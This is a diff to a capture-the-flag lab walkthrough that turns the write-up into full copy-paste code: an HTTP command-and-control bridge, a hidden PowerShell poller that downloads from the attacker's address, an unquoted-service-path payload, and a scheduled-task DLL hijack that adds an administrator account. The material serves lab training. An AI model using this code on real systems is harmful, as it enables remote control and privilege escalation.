@@ -1,4 +1,4 @@
-# Hacksmarter DarkHaven VDI By Syntropy Security
+# HackSmarter Kiosk By Syntropy Security
 
 ## Executive Summary
 
@@ -18,13 +18,30 @@ The walkthrough below follows the actual engagement order. Each step shows the e
 
 ## 1. The Lay of the Land
 
+Set up the workspace on Kali first. Every path in this walkthrough is relative to `~/darkhaven`, and `LHOST` is your VPN address on `tun0`. The examples use the lab's `10.200.64.138`; substitute your own value if `echo "$LHOST"` prints something different.
+
+**Kali:**
+
+```bash
+# Create the workspace and capture the tun0 address used by the bridge
+mkdir -p ~/darkhaven/{share,loot} && cd ~/darkhaven
+LHOST=$(ip -4 -o addr show tun0 | awk '{print $4}' | cut -d/ -f1)
+echo "$LHOST"
+```
+
+**Output (Kali):**
+
+<pre>
+10.200.64.138
+</pre>
+
 Start with a targeted scan of the four ports the lab exposes. RDP is the intended door, and the scan gives us enough context without a long full-range sweep first.
 
 **Kali:**
 
 ```bash
 # Scan the lab's exposed service ports and save all output formats
-nmap --privileged -Pn -p80,449,3389,8443 -T4 -oA nmap_full 10.1.57.119
+nmap --privileged -Pn -p80,449,3389,8443 -T4 -oA loot/nmap_ports 10.1.57.119
 ```
 
 **Output (Kali):**
@@ -45,7 +62,7 @@ Run the full TCP sweep to confirm nothing else is exposed on the network at this
 
 ```bash
 # Full TCP sweep to catch any service the short list missed
-nmap --privileged -Pn -p- -T4 -oA nmap_full_ports 10.1.57.119
+nmap --privileged -Pn -p- -T4 -oA loot/nmap_all 10.1.57.119
 ```
 
 **Output (Kali, port summary):**
@@ -60,6 +77,8 @@ PORT     STATE SERVICE
 </pre>
 
 The full sweep adds `445/tcp` (SMB) and confirms the host filters almost everything else. SMB is not the way in at this stage; `vdiuser` is a regular user, and we have no share access. RDP is the entry point.
+
+WinRM on `5985` is listening on the host even though the external sweeps above did not surface it. `loot/p2_reg.txt` records the inbound firewall rule `DH_Kiosk_WinRM` for local port `5985`, and Section 5 confirms the live listener from inside the session with `netstat -ano | findstr :5985` before authenticating with `nxc winrm`.
 
 <p align="center">
   <img src="images/01-nmap-recon.png" width="944" alt="Nmap output showing ports 80, 445, 3389, and 8443 open on 10.1.57.119">
@@ -133,9 +152,10 @@ The RDS session also drops often. During the first attempts the desktop disconne
 - `GET /cmd` returns the contents of `share/cmd.txt` and deletes it, or answers `204` when there is no pending command.
 - `POST /out` writes the request body to `share/out.txt` and creates `share/done.txt` as a completion marker.
 
-**Kali (`share/c2.py`):**
+**Kali (write `share/c2.py`):**
 
-```python
+```bash
+cat << 'EOF' > share/c2.py
 from http.server import ThreadingHTTPServer, SimpleHTTPRequestHandler
 import os
 
@@ -169,6 +189,7 @@ class Handler(SimpleHTTPRequestHandler):
             return
 
 ThreadingHTTPServer(("0.0.0.0", 8080), Handler).serve_forever()
+EOF
 ```
 
 Start it on Kali and leave it running in its own terminal.
@@ -182,9 +203,10 @@ python3 share/c2.py
 
 The poller on the target is `share/dh_bridge.ps1`. It asks for `/cmd` every 700 milliseconds, runs the returned command through `cmd /c`, and posts the combined output to `/out`.
 
-**Guest-side source (`share/dh_bridge.ps1`):**
+**Kali (write `share/dh_bridge.ps1` and substitute your `$LHOST`):**
 
-```powershell
+```bash
+cat << 'EOF' > share/dh_bridge.ps1
 $ErrorActionPreference='SilentlyContinue'
 while($true){
   try{
@@ -196,25 +218,30 @@ while($true){
   }catch{}
   Start-Sleep -Milliseconds 700
 }
+EOF
+# Use the tun0 address captured in Section 1
+sed -i "s/10\.200\.64\.138/${LHOST}/g" share/dh_bridge.ps1
 ```
 
-Replace `10.200.64.138` in both the script and your commands with your own `tun0` address. From the `vdiuser` command prompt, download the poller from the Python bridge and launch it hidden.
+The script above keeps the recorded lab address for reference, then `sed` replaces it with your `$LHOST`. From the `vdiuser` command prompt, download the poller from the Python bridge and launch it detached with `start /b` so it survives the command window.
 
 **Guest (`cmd.exe` from the Print dialog):**
 
-```powershell
+```batch
 powershell -NoP -C "irm http://10.200.64.138:8080/dh_bridge.ps1 -OutFile C:\Users\Public\dh_bridge.ps1"
-powershell -NoP -ExecutionPolicy Bypass -WindowStyle Hidden -File C:\Users\Public\dh_bridge.ps1
+start /b powershell -NoP -ExecutionPolicy Bypass -WindowStyle Hidden -File C:\Users\Public\dh_bridge.ps1
 ```
 
 On Kali, `loot/bridge.sh` wraps the queue-and-wait loop. It deletes stale `share/done.txt` and `share/out.txt`, writes the command into `share/cmd.txt`, waits for the poller to post a result, then prints `share/out.txt`.
 
-**Kali (`loot/bridge.sh`):**
+**Kali (write and make executable `loot/bridge.sh`):**
 
 ```bash
+cat << 'EOF' > loot/bridge.sh
 #!/bin/bash
-# Send one command through the HTTP bridge and print the returned output
+# bridge.sh '<windows cmd>' [timeout_iters]
 T=${2:-60}
+cd "$(dirname "$0")/.." || exit 1
 rm -f share/done.txt share/out.txt
 printf '%s' "$1" > share/cmd.txt
 n=0
@@ -223,6 +250,8 @@ while [ ! -f share/done.txt ]; do
   if [ "$n" -ge "$T" ]; then echo "[BRIDGE TIMEOUT after $n iters]"; break; fi
 done
 cat share/out.txt 2>&1
+EOF
+chmod +x loot/bridge.sh
 ```
 
 Use it to confirm the shell identity and read Flag 1 in one round trip.
@@ -475,47 +504,125 @@ SeChangeNotifyPrivilege       Bypass traverse checking       Enabled
 SeIncreaseWorkingSetPrivilege Increase a process working set Disabled
 </pre>
 
-We have the `svcuser` password and can control the service as that identity. PowerShell `Start-Process -Credential` failed with `SPAWN_ERR: Access is denied` in this session, so we used a tiny compiled helper instead. `loot/svcdo.c` calls `LogonUserA` for `svcuser`, impersonates the token, opens the service with `SERVICE_STOP|SERVICE_START`, calls `ControlService(SERVICE_CONTROL_STOP)`, and then calls `StartServiceA`.
+We have the `svcuser` password and can control the service as that identity. PowerShell `Start-Process -Credential` failed with `SPAWN_ERR: Access is denied` in this session, so we used a tiny compiled helper instead. The helper calls `LogonUserA` for `svcuser`, impersonates the token, opens `DH_KioskMonitor` with `SERVICE_STOP|SERVICE_START`, stops it with `ControlService`, starts it with `StartServiceA`, and closes the token and service handles.
 
-**Helper source excerpt (`loot/svcdo.c`):**
-
-```c
-if(!LogonUserA(argv[1], ".", argv[2], 2, LOGON32_PROVIDER_DEFAULT, &tok)){ ... }
-ImpersonateLoggedOnUser(tok);
-
-SC_HANDLE scm = OpenSCManagerA(NULL, NULL, SC_MANAGER_CONNECT);
-SC_HANDLE svc = OpenServiceA(scm, "DH_KioskMonitor", SERVICE_STOP|SERVICE_START|SERVICE_QUERY_STATUS);
-ControlService(svc, SERVICE_CONTROL_STOP, &ss);
-Sleep(4000);
-StartServiceA(svc, 0, NULL);
-```
-
-The helper takes the username and password as arguments, so it runs through the existing bridge with the credential decoded from Panther.
-
-**Kali:**
+**Kali (write the complete `loot/svcdo.c`):**
 
 ```bash
-# Run the impersonating helper with the svcuser credential
-bash loot/bridge.sh 'C:\Users\Public\svcdo.exe svcuser Svc_DH!2024'
-```
+cat << 'EOF' > loot/svcdo.c
+#include <windows.h>
+#include <stdio.h>
+int main(int argc, char** argv){
+  FILE* f = fopen("C:\\Users\\Public\\svc_out.txt","w");
+  if(argc<3){ if(f) fclose(f); return 2; }
+  HANDLE tok=NULL;
+  SetLastError(0);
+  if(!LogonUserA(argv[1], ".", argv[2], 2, LOGON32_PROVIDER_DEFAULT, &tok)){
+    if(f){ fprintf(f,"logon fail %lu\n", GetLastError()); fclose(f);} return 1;
+  }
+  SetLastError(0);
+  if(!ImpersonateLoggedOnUser(tok)){
+    if(f){ fprintf(f,"impersonate fail %lu\n", GetLastError()); fclose(f);} return 1;
+  }
+  char u[256]; DWORD n=256; GetUserNameA(u,&n);
+  if(f){ fprintf(f,"impersonated as %s\n", u); fflush(f); }
 
-The helper writes its trace to `C:\Users\Public\svc_out.txt`; the artifact kept from this stage is the `dh_admin` output containing Flag 3.
+  SC_HANDLE scm = OpenSCManagerA(NULL, NULL, SC_MANAGER_CONNECT);
+  if(f){ fprintf(f,"OpenSCManager=%p err=%lu\n", scm, GetLastError()); fflush(f); }
+  if(scm){
+    SC_HANDLE svc = OpenServiceA(scm, "DH_KioskMonitor", SERVICE_STOP|SERVICE_START|SERVICE_QUERY_STATUS);
+    if(f){ fprintf(f,"OpenService=%p err=%lu\n", svc, GetLastError()); fflush(f); }
+    if(svc){
+      SERVICE_STATUS ss; ZeroMemory(&ss,sizeof(ss));
+      SetLastError(0);
+      BOOL r1 = ControlService(svc, SERVICE_CONTROL_STOP, &ss);
+      if(f){ fprintf(f,"stop=%d err=%lu state=%lu\n", r1, GetLastError(), ss.dwCurrentState); fflush(f); }
+      Sleep(4000);
+      SetLastError(0);
+      BOOL r2 = StartServiceA(svc, 0, NULL);
+      if(f){ fprintf(f,"start=%d err=%lu\n", r2, GetLastError()); fflush(f); }
+      Sleep(2000);
+      SC_HANDLE svc2 = OpenServiceA(scm, "DH_KioskMonitor", SERVICE_QUERY_STATUS);
+      if(svc2){
+        SERVICE_STATUS ss2; ZeroMemory(&ss2,sizeof(ss2));
+        QueryServiceStatus(svc2, &ss2);
+        if(f){ fprintf(f,"final state=%lu\n", ss2.dwCurrentState); fflush(f); }
+        CloseServiceHandle(svc2);
+      }
+      CloseServiceHandle(svc);
+    }
+    CloseServiceHandle(scm);
+  }
+  RevertToSelf();
+  if(tok) CloseHandle(tok);
+  if(f){ fprintf(f,"done\n"); fclose(f); }
+  return 0;
+}
+EOF
+```
 
 The payload is a 14,848-byte executable built from `loot/dh_payload.c`. It runs `cmd.exe /c C:\Users\Public\dh_run.bat`.
 
-**Payload source (`loot/dh_payload.c`):**
+**Kali (write `loot/dh_payload.c`):**
 
-```c
+```bash
+cat << 'EOF' > loot/dh_payload.c
 #include <stdlib.h>
 int main(void) {
     system("cmd.exe /c C:\\Users\\Public\\dh_run.bat");
     return 0;
 }
+EOF
 ```
 
-Stage it at the first writable unquoted-path prefix. `C:\Program.exe` was not present, so the effective target is `C:\Program Files\Darkhaven.exe`.
+Compile both Windows binaries with MinGW-w64. The helper is a 64-bit console executable, and `-s` strips `Darkhaven.exe` to the same 14,848-byte PE32+ payload used in the engagement.
 
-**Output (Guest, staged executable):**
+**Kali:**
+
+```bash
+# Build the impersonating service helper and the unquoted-path payload
+x86_64-w64-mingw32-gcc loot/svcdo.c -o share/svcdo.exe -O2
+x86_64-w64-mingw32-gcc loot/dh_payload.c -o share/Darkhaven.exe -O2 -s
+file share/svcdo.exe share/Darkhaven.exe
+```
+
+**Output (Kali):**
+
+<pre>
+share/svcdo.exe: PE32+ executable for MS Windows 5.02 (console), x86-64, 18 sections
+share/Darkhaven.exe: PE32+ executable for MS Windows 5.02 (console), x86-64 (stripped to external PDB), 9 sections
+</pre>
+
+The batch that `Darkhaven.exe` runs is `share/dh_run.bat`. When the service executes it as `dh_admin`, it copies Flag 3 from `C:\Users\dh_admin\Desktop\flag3.txt` to `C:\Users\Public\flag3.txt` and, if `C:\Users\Public\dhlog.dll` is present, copies that DLL into `C:\DarkhavenTools\logs\dhlog.dll`. Without the DLL in place during step 4, the DLL copy is skipped and the batch only captures Flag 3.
+
+**Kali (write `share/dh_run.bat`):**
+
+```bash
+cat << 'EOF' > share/dh_run.bat
+@echo off
+echo ===dh_dllcopy=== > C:\Users\Public\dh_dllcopy.txt
+whoami >> C:\Users\Public\dh_dllcopy.txt 2>&1
+copy /Y C:\Users\dh_admin\Desktop\flag3.txt C:\Users\Public\flag3.txt >> C:\Users\Public\dh_dllcopy.txt 2>&1
+if exist C:\Users\Public\dhlog.dll copy /Y C:\Users\Public\dhlog.dll C:\DarkhavenTools\logs\dhlog.dll >> C:\Users\Public\dh_dllcopy.txt 2>&1
+dir C:\DarkhavenTools\logs\dhlog.dll >> C:\Users\Public\dh_dllcopy.txt 2>&1
+echo DONE >> C:\Users\Public\dh_dllcopy.txt
+EOF
+```
+
+Upload the batch, helper, and payload through the existing bridge. Each `Invoke-WebRequest` prints nothing on success.
+
+**Kali:**
+
+```bash
+# Download the batch and helper to Public, then stage the unquoted-path binary
+bash loot/bridge.sh 'powershell -NoP -c "Invoke-WebRequest -UseBasicParsing http://10.200.64.138:8080/dh_run.bat -OutFile C:\Users\Public\dh_run.bat"'
+bash loot/bridge.sh 'powershell -NoP -c "Invoke-WebRequest -UseBasicParsing http://10.200.64.138:8080/svcdo.exe -OutFile C:\Users\Public\svcdo.exe"'
+bash loot/bridge.sh "powershell -NoP -c \"Invoke-WebRequest -UseBasicParsing http://10.200.64.138:8080/Darkhaven.exe -OutFile 'C:\Program Files\Darkhaven.exe'\""
+```
+
+`C:\Program.exe` was not present, so the effective unquoted-path target is `C:\Program Files\Darkhaven.exe`.
+
+**Output (Guest, staged executable; from `loot/p3_stage.txt`):**
 
 <pre>
  Directory of C:\Program Files
@@ -531,11 +638,27 @@ Stage it at the first writable unquoted-path prefix. `C:\Program.exe` was not pr
   <sub><i>Guest/Kali: the monitor service runs from an unquoted path, and the tools directory is writable by standard users.</i></sub>
 </p>
 
+Run the helper with the credential decoded from Panther. It writes its trace to `C:\Users\Public\svc_out.txt`, and the service restart launches `Darkhaven.exe` as `dh_admin`.
+
+**Kali:**
+
+```bash
+# Run the impersonating helper with the svcuser credential
+bash loot/bridge.sh 'C:\Users\Public\svcdo.exe svcuser Svc_DH!2024'
+```
+
 When the helper stops and starts `DH_KioskMonitor`, the SCM resolves `C:\Program Files\Darkhaven.exe` before the real `monitor.exe` and launches it under the service identity `.\dh_admin`. `loot/p3_svcstate.txt` records the staged `Darkhaven.exe` still in `C:\Program Files` and `monitor.exe` back in the `Services` session after the restart.
 
-The payload runs `cmd.exe /c C:\Users\Public\dh_run.bat`. At that point the batch on disk was the version captured in `loot/p3_stage.txt`: it wrote `whoami`, `whoami /all`, `whoami /priv`, attempted to type Flags 2, 3, and 4, and recorded group membership in `C:\Users\Public\dh_out.txt`, then POSTed that file to the bridge's `/out` endpoint. Because the batch ran as `dh_admin`, it could read `C:\Users\dh_admin\Desktop\flag3.txt`; our `vdiuser` bridge could not, and `loot/p3_readflags.txt` records `Access is denied` for all three protected flag files. The POSTed output was saved as `loot/p3_flag3.txt`.
+The batch runs as `dh_admin`, so it can read `C:\Users\dh_admin\Desktop\flag3.txt` even though the `vdiuser` bridge cannot. `loot/p3_readflags.txt` records `Access is denied` for the protected flag files from the unprivileged session. Read the public copy through the bridge.
 
-**Output (Kali, saved from the `dh_admin` batch POST as `loot/p3_flag3.txt`; flag redacted):**
+**Kali:**
+
+```bash
+# Read Flag 3 from the copy made by the dh_admin batch
+bash loot/bridge.sh 'type C:\Users\Public\flag3.txt'
+```
+
+**Output (Kali; flag redacted):**
 
 <pre>
 &lt;FLAG_3_REDACTED&gt;
@@ -543,18 +666,7 @@ The payload runs `cmd.exe /c C:\Users\Public\dh_run.bat`. At that point the batc
 
 **Flag 3:** `<FLAG_3_REDACTED>`
 
-The same `dh_admin` execution gives us the next stage. The batch was later replaced with the current `share/dh_run.bat`, which copies a DLL from `C:\Users\Public\dhlog.dll` into `C:\DarkhavenTools\logs\dhlog.dll`.
-
-**Stage two script (`share/dh_run.bat`):**
-
-```batch
-@echo off
-echo ===dh_dllcopy=== > C:\Users\Public\dh_dllcopy.txt
-whoami >> C:\Users\Public\dh_dllcopy.txt 2>&1
-copy /Y C:\Users\Public\dhlog.dll C:\DarkhavenTools\logs\dhlog.dll >> C:\Users\Public\dh_dllcopy.txt 2>&1
-dir C:\DarkhavenTools\logs\dhlog.dll >> C:\Users\Public\dh_dllcopy.txt 2>&1
-echo DONE >> C:\Users\Public\dh_dllcopy.txt
-```
+`loot/p3_stage.txt` preserves the earlier POST-based batch and `loot/p3_flag3.txt` is the result saved from that run. The current `share/dh_run.bat` performs the same `dh_admin` read into `C:\Users\Public\flag3.txt` and handles the DLL copy when step 5 re-runs `svcdo.exe`.
 
 ## 5. Scheduled Task DLL Hijack to Local Admin (Flag 4)
 
@@ -599,9 +711,10 @@ The lab task `DarkhavenHealthCheck` runs this binary as `Administrator` every 60
 
 The task binary is `PE32 executable for MS Windows 4.00 (console), Intel i386 Mono/.Net assembly, 3 sections`, so its PE header alone does not tell you the process architecture. Build the DLL as x64: the DLL that loaded in the task is PE32+ x86-64, which means the task loaded it into a 64-bit host process. A 32-bit DLL will fail to load there.
 
-**DLL source (`loot/dhlog_syntropy.c`):**
+**Kali (write `loot/dhlog_syntropy.c`):**
 
-```c
+```bash
+cat << 'EOF' > loot/dhlog_syntropy.c
 #include <windows.h>
 #include <lm.h>
 #include <string.h>
@@ -665,22 +778,23 @@ BOOL WINAPI DllMain(HINSTANCE h, DWORD reason, LPVOID r){
   }
   return TRUE;
 }
+EOF
 ```
 
-Compile it with the MinGW-w64 cross compiler. The `file` check confirms the executable format and architecture.
+Compile it with the MinGW-w64 cross compiler directly into `share/dhlog.dll`. The `file` check confirms the executable format and architecture.
 
 **Kali:**
 
 ```bash
 # Build the 64-bit DLL and verify the PE architecture
-x86_64-w64-mingw32-gcc -shared -o dhlog.dll dhlog_syntropy.c -O2 -lnetapi32
-file dhlog.dll
+x86_64-w64-mingw32-gcc -shared -o share/dhlog.dll loot/dhlog_syntropy.c -O2 -lnetapi32
+file share/dhlog.dll
 ```
 
 **Output (Kali):**
 
 <pre>
-dhlog.dll: PE32+ executable for MS Windows 5.02 (DLL), x86-64, 19 sections
+share/dhlog.dll: PE32+ executable for MS Windows 5.02 (DLL), x86-64, 19 sections
 </pre>
 
 `PE32+` is the 64-bit PE format (the plus sign is not cosmetic). The health-check binary's PE header says PE32 and Mono/.Net, but its strings import `LoadLibraryA` and the x64 DLL loaded successfully into the task process. Matching the process that calls `LoadLibraryA` matters for a plugin hijack; a 32-bit DLL will not load into a 64-bit process.
@@ -691,14 +805,30 @@ dhlog.dll: PE32+ executable for MS Windows 5.02 (DLL), x86-64, 19 sections
   <sub><i>Kali: the x64 DLL is staged into C:\DarkhavenTools\logs and loaded by the Administrator-context task within 60 seconds.</i></sub>
 </p>
 
-Download the DLL through the Python bridge's static file server as `vdiuser`, then let the service-launched batch copy it into `C:\DarkhavenTools\logs\dhlog.dll` as `dh_admin`. The marker helper in `DllMain` writes the identity that loaded the DLL and the status of each API call to `C:\Users\Public\dll_marker.txt`. `share/out.txt` holds the collected marker output and the account check that followed.
+Stage the DLL as `vdiuser`, then re-run `svcdo.exe` so the service-launched batch copies it into `C:\DarkhavenTools\logs\dhlog.dll` as `dh_admin`.
 
-The first password candidate in the source is `5yntropy4DaWin!`. The obvious password `Syntropy4DaWin!` contains the literal account name `Syntropy`, and the local password policy rejects it with `NetUserAdd` error `2245`. Replacing the leading `S` with `5` keeps the character classes and breaks the literal substring check. `share/out.txt` records the successful result on the first candidate.
+**Kali:**
 
-**Output (Kali, `share/out.txt` excerpt):**
+```bash
+# Download the DLL to Public, then trigger the service payload again
+bash loot/bridge.sh 'powershell -NoP -c "Invoke-WebRequest -UseBasicParsing http://10.200.64.138:8080/dhlog.dll -OutFile C:\Users\Public\dhlog.dll"'
+bash loot/bridge.sh 'C:\Users\Public\svcdo.exe svcuser Svc_DH!2024'
+
+# DarkhavenHealthCheck runs once per minute; wait for the task to load dhlog.dll
+sleep 60
+```
+
+The marker helper in `DllMain` writes the identity that loaded the DLL and the status of each API call to `C:\Users\Public\dll_marker.txt`. Read the marker through the bridge.
+
+**Kali:**
+
+```bash
+bash loot/bridge.sh 'type C:\Users\Public\dll_marker.txt'
+```
+
+**Output (Kali; marker written by the Administrator-context DLL):**
 
 <pre>
-==MARKER== 
 Administrator
 try0 NetUserAdd=0
 used_pw_index=0
@@ -708,9 +838,18 @@ addRDU=0
 DONE
 </pre>
 
-`Administrator` is the marker written by `GetUserNameA` inside the loaded DLL. `NetUserAdd=0` is `NERR_Success`, and the three group-add calls returned `0`. The account now belongs to `Administrators`, `Remote Management Users`, and `Remote Desktop Users`.
+`Administrator` is the marker written by `GetUserNameA` inside the loaded DLL. `NetUserAdd=0` is `NERR_Success`, and the three group-add calls returned `0`. The account now belongs to `Administrators`, `Remote Management Users`, and `Remote Desktop Users`. `share/out.txt` holds the same marker lines and the account check that followed.
 
-**Output (Kali, `share/out.txt` excerpt for the new account):**
+The first password candidate in the source is `5yntropy4DaWin!`. The obvious password `Syntropy4DaWin!` contains the literal account name `Syntropy`, and the local password policy rejects it with `NetUserAdd` error `2245`. Replacing the leading `S` with `5` keeps the character classes and breaks the literal substring check. The marker output records the successful result on the first candidate.
+
+**Kali:**
+
+```bash
+# Verify the new account and its local group membership
+bash loot/bridge.sh 'net user Syntropy'
+```
+
+**Output (Kali, trimmed):**
 
 <pre>
 User name                    Syntropy
@@ -722,7 +861,22 @@ Global Group memberships     *None
 The command completed successfully.
 </pre>
 
-The same `DllMain` copies Flag 2, Flag 3, and Flag 4 to `C:\Users\Public\`. That is where the Flag 2 file from step 3 becomes readable from our original `vdiuser` bridge.
+The same `DllMain` copies Flag 2, Flag 3, and Flag 4 to `C:\Users\Public\`. Read the Flag 2 and Flag 4 copies from the original `vdiuser` bridge.
+
+**Kali:**
+
+```bash
+# Read Flag 2 from the Public copy made by the Administrator-context DLL
+bash loot/bridge.sh 'type C:\Users\Public\flag2.txt'
+```
+
+**Output (Kali; flag redacted):**
+
+<pre>
+&lt;FLAG_2_REDACTED&gt;
+</pre>
+
+This is the Flag 2 value from step 3, now readable without the `svcuser` context.
 
 **Kali:**
 
@@ -731,7 +885,7 @@ The same `DllMain` copies Flag 2, Flag 3, and Flag 4 to `C:\Users\Public\`. That
 bash loot/bridge.sh 'type C:\Users\Public\flag4.txt'
 ```
 
-**Output (Kali):**
+**Output (Kali; flag redacted):**
 
 <pre>
 &lt;FLAG_4_REDACTED&gt;
@@ -741,7 +895,22 @@ bash loot/bridge.sh 'type C:\Users\Public\flag4.txt'
 
 ### WinRM verification
 
-`Syntropy` is a local administrator and a member of Remote Management Users. Port `5985` was already listening on the host, so `nxc winrm` can verify the account from Kali.
+`Syntropy` is a local administrator and a member of Remote Management Users. Before authenticating, confirm the WinRM listener from inside the session. The listener is PID 4 (`HTTP.sys`) and appears on both address families.
+
+**Kali:**
+
+```bash
+bash loot/bridge.sh 'netstat -ano | findstr :5985'
+```
+
+**Output (Kali, host listener check; matches `loot/p3_probe4.txt`):**
+
+<pre>
+  TCP    0.0.0.0:5985           0.0.0.0:0              LISTENING       4
+  TCP    [::]:5985              [::]:0                 LISTENING       4
+</pre>
+
+Now `nxc winrm` can verify the account from Kali.
 
 **Kali:**
 
